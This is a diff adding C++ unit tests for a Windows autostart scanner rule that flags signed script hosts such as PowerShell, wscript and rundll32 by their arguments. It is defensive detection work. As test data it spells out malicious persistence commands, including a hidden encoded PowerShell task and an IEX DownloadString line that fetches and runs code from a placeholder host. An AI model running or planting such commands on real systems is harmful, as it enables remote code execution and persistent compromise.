@@ -72,6 +72,43 @@ int main() {
     CHECK(j.find("C:\\\\Users\\\\x") != std::string::npos);
     CHECK(j.find("مش موقّع") != std::string::npos);
 
+    // signed script hosts: the arguments decide (v0.7 let all of these through because the host is signed)
+    {
+        auto ps = file(R"(C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe)", true, "Valid");
+        auto ws = file(R"(C:\Windows\System32\wscript.exe)", true, "Valid");
+        auto rd = file(R"(C:\Windows\System32\rundll32.exe)", true, "Valid");
+        auto cm = file(R"(C:\Windows\System32\cmd.exe)", true, "Valid");
+        std::vector<Autostart> h = {
+            {"task", "\\Upd", "Tasks", "powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AA==", "SYSTEM", ps},
+            {"task", "\\Cfg", "Tasks", "powershell -nop -c \"IEX (New-Object Net.WebClient).DownloadString('https://x.example/a')\"", "Current user", ps},
+            {"run", "Helper", "HKCU\\...\\Run", "wscript.exe //B \"C:\\Users\\x\\AppData\\Roaming\\h\\h.vbs\"", "Current user", ws},
+            {"run", "Dll", "HKCU\\...\\Run", "rundll32.exe C:\\Users\\x\\AppData\\Local\\d\\d.dll,Start", "Current user", rd},
+            {"task", "\\Quiet", "Tasks", "powershell.exe -WindowStyle Hidden -File \"C:\\Program Files\\Vendor\\tray.ps1\"", "Current user", ps},
+            {"task", "\\Env", "Tasks", "cmd.exe /c %APPDATA%\\x\\run.bat", "Current user", cm},
+            // quiet: Windows' own uses and a script from Program Files
+            {"run", "Ok1", "HKLM\\...\\Run", "rundll32.exe C:\\Windows\\System32\\shell32.dll,Control_RunDLL", "All users", rd},
+            {"task", "\\Ok2", "Tasks", "powershell.exe -NoProfile -File \"C:\\Program Files\\Vendor\\clean.ps1\"", "SYSTEM", ps},
+            {"task", "\\Ok3", "Tasks", "C:\\Users\\x\\AppData\\Local\\Discord\\Update.exe --processStart Discord.exe", "Current user",
+             file(R"(C:\Users\x\AppData\Local\Discord\Update.exe)", true, "Valid")},
+        };
+        auto s = checkScriptHosts(h);
+        CHECK(s.size() == 6);
+        if (s.size() == 6) {
+            CHECK(s[0].key == "script-host:task:\\Upd" && s[0].sev == Sev::High && s[0].ioc);
+            CHECK(s[1].key == "script-host:task:\\Cfg" && s[1].sev == Sev::High && s[1].ioc);
+            CHECK(s[2].key == "script-host:run:Helper" && s[2].sev == Sev::High && !s[2].ioc);
+            CHECK(s[3].key == "script-host:run:Dll" && s[3].sev == Sev::Med);
+            CHECK(s[4].key == "script-host:task:\\Quiet" && s[4].sev == Sev::Med);
+            CHECK(s[5].key == "script-host:task:\\Env" && s[5].sev == Sev::High);
+            CHECK(s[0].attack.size() >= 2 && s[0].attack[0] == "T1053.005");
+        }
+        // signature check alone sees none of them (the gap this rule closes)
+        CHECK(checkAutostarts(h).empty());
+        // a bare "-e" with a short word is not an encoded command (e.g. -ExecutionPolicy Bypass is caught by nothing here)
+        std::vector<Autostart> ep = {{"task", "\\Ep", "Tasks", "powershell -ExecutionPolicy Bypass -File \"C:\\Program Files\\V\\a.ps1\"", "SYSTEM", ps}};
+        CHECK(checkScriptHosts(ep).empty());
+    }
+
     std::printf("%d passed, %d failed\n", passed, failed);
     return failed ? 1 : 0;
 }
